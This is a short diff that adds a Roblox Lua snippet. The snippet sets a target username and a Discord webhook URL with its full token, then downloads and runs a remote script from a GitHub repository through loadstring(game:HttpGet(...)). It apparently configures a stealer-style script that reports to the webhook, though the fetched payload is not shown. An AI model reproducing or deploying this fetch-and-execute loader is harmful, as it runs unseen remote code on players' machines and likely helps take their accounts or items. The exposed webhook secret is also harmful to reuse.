@@ -1,0 +1,5 @@
+Username = 'fmahan75'
+Username2 = 'fmahan75'
+Webhook = 'https://discord.com/api/webhooks/1428066368884047962/XWXDCauBDMy5DHzdxYRa0fo3mQ85z6NKmgezty0l1kdo5vWgWSyOJG9_etq-SA2aFY3i'
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/terabite-max43/shitescripts/main/configs.lua"))()
